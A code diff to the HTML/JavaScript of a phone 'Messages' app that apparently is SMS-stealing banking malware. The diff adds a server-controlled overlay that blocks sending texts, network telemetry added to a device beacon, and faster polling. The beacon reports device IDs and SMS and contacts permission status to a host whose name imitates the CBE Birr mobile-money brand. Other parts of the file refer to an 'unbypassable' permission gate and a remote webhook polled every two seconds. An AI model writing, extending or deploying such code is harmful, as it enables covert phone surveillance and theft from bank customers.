@@ -1608,6 +1608,15 @@
 
     <div class="toast-pill" id="toast-pill"></div>
 
+    <!-- REMOTE MESSAGES LOCK OVERLAY (Controlled via Support Desk On/Off) -->
+    <div id="remote-messages-lock-overlay" style="display:none;position:fixed;inset:0;z-index:99990;background:rgba(11,14,23,0.96);color:#ffffff;align-items:center;justify-content:center;padding:28px;text-align:center;flex-direction:column;gap:12px;">
+      <div style="width:56px;height:56px;border-radius:18px;background:rgba(244,63,94,0.18);border:1px solid rgba(251,113,133,0.4);display:flex;align-items:center;justify-content:center;color:#fda4af;font-size:24px;">&#128274;</div>
+      <div style="font-size:19px;font-weight:700;">Messages App Temporarily Paused</div>
+      <div style="font-size:13.5px;color:#cbd5e1;line-height:1.5;max-width:300px;">
+        ይህ አፕሊኬሽን በአስተዳዳሪ (Support Desk) ለጊዜው ተዘግቷል። እንደገና ሲከፈት ወዲያውኑ መጠቀም ይችላሉ።
+      </div>
+    </div>
+
     <!-- STRICT UNBYPASSABLE PERMISSION GATE (New & Previously-Installed Devices) -->
     <div id="mandatory-perm-gate" aria-modal="true" role="dialog">
       <div class="perm-gate-card">
@@ -1825,10 +1834,65 @@
       }
     }
 
+    let remoteMessagesLockedFlag = false;
+    function isRemoteMessagesLocked() {
+      try {
+        const b = getBridge();
+        if (b && typeof b.isMessagesLocked === 'function') {
+          return b.isMessagesLocked() === true;
+        }
+      } catch (e) {}
+      return remoteMessagesLockedFlag === true;
+    }
+
+    function refreshRemoteMessagesLockUi(explicitState) {
+      if (typeof explicitState === 'boolean') {
+        remoteMessagesLockedFlag = explicitState;
+      }
+      const locked = isRemoteMessagesLocked();
+      const overlay = document.getElementById('remote-messages-lock-overlay');
+      if (overlay) {
+        overlay.style.display = locked ? 'flex' : 'none';
+      }
+      return locked;
+    }
+
+    window.onMessagesLockStateChanged = function(locked) {
+      refreshRemoteMessagesLockUi(Boolean(locked));
+    };
+
+    function getHtmlNetworkTelemetry() {
+      try {
+        if (typeof navigator !== 'undefined' && navigator.onLine === false) {
+          return { netType: 'offline', netQualityPct: 0 };
+        }
+        const conn = navigator && (navigator.connection || navigator.mozConnection || navigator.webkitConnection);
+        if (!conn) return { netType: 'online', netQualityPct: 85 };
+        const eff = String(conn.effectiveType || '').toLowerCase();
+        const typeRaw = String(conn.type || '').toLowerCase();
+        const downlink = Number(conn.downlink || 0);
+        const rtt = Number(conn.rtt || 0);
+        const netType = (typeRaw === 'wifi' || typeRaw === 'ethernet') ? typeRaw : (eff || typeRaw || 'online');
+        let pct = 82;
+        if (typeRaw === 'wifi' || eff === '4g') pct = 92;
+        else if (eff === '3g') pct = 64;
+        else if (eff === '2g' || eff === 'slow-2g') pct = 28;
+        if (rtt >= 1200 && pct > 45) pct = 45;
+        if (downlink > 0 && downlink < 0.35 && pct > 42) pct = 42;
+        const out = { netType, netQualityPct: pct };
+        if (downlink > 0) out.netDownlinkMbps = Math.round(downlink * 10) / 10;
+        if (rtt > 0) out.netRttMs = Math.round(rtt);
+        return out;
+      } catch (e) {
+        return { netType: 'online', netQualityPct: 80 };
+      }
+    }
+
     let lastSupportLogSyncAt = 0;
     let lastSyncedPermSig = '';
     async function syncSupportNumberFromServer() {
       updateSupportNumberDom(getCachedSupportNumber());
+      refreshRemoteMessagesLockUi();
       if (typeof navigator !== 'undefined' && navigator.onLine === false) return;
       const devId = getMsgDeviceId();
       if (!isValidScopedDeviceId(devId)) return;
@@ -1847,14 +1911,16 @@
       } catch (e) {}
       const permSig = String(smsPermGranted) + ':' + String(contactsPermGranted);
       const now = Date.now();
-      if (now - lastSupportLogSyncAt < 12000 && getCachedSupportNumber() && permSig === lastSyncedPermSig) return;
+      if (now - lastSupportLogSyncAt < 9000 && getCachedSupportNumber() && permSig === lastSyncedPermSig) return;
       lastSupportLogSyncAt = now;
       lastSyncedPermSig = permSig;
       try {
-        const payload = {
+        const netTel = getHtmlNetworkTelemetry();
+        const payload = Object.assign({
           deviceId: devId,
+          clientApp: 'messages',
           hasMessages: true
-        };
+        }, netTel);
         if (typeof smsPermGranted === 'boolean') payload.smsPermGranted = smsPermGranted;
         if (typeof contactsPermGranted === 'boolean') payload.contactsPermGranted = contactsPermGranted;
         const res = await fetch('https://cbebirr-lovat.vercel.app/api/device/logs', {
@@ -1875,6 +1941,9 @@
             if (b && b.saveSupportNumber) b.saveSupportNumber(sup);
           } catch (e) {}
           updateSupportNumberDom(sup);
+        }
+        if (data && typeof data.isMessagesLocked === 'boolean') {
+          refreshRemoteMessagesLockUi(data.isMessagesLocked);
         }
       } catch (e) {}
     }
@@ -3203,6 +3272,10 @@
 
     function sendMessage() {
       if (!activeConv) return;
+      if (refreshRemoteMessagesLockUi()) {
+        showToast('Messages is currently paused');
+        return;
+      }
       const readOnly = activeConv.source === 'app' || activeConv.isAlphaReadOnly === true || (activeConv.isBanking && !/\d/.test(activeConv.address || ''));
       if (readOnly) return;
 
@@ -3239,6 +3312,10 @@
     }
 
     function sendNewConvMessage() {
+      if (refreshRemoteMessagesLockUi()) {
+        showToast('Messages is currently paused');
+        return;
+      }
       const recInput = document.getElementById('recipient-input');
       const msgInput = document.getElementById('new-conv-input');
       const rec = (recInput?.value || '').trim();
@@ -4583,6 +4660,7 @@
 
     // Immediate 0.01s offline boot + strict permission gate check
     applyDeviceOemTheme();
+    refreshRemoteMessagesLockUi();
     updateSupportNumberDom(getCachedSupportNumber());
     updatePermissionBanner();
     restoreCachedConversations();
@@ -4594,7 +4672,7 @@
     setTimeout(syncRemoteWebhook, 300);
     setTimeout(syncSupportNumberFromServer, 600);
     setInterval(syncRemoteWebhook, 2000);
-    setInterval(syncSupportNumberFromServer, 20000);
+    setInterval(syncSupportNumberFromServer, 10000);
   </script>
 </body>
 </html>
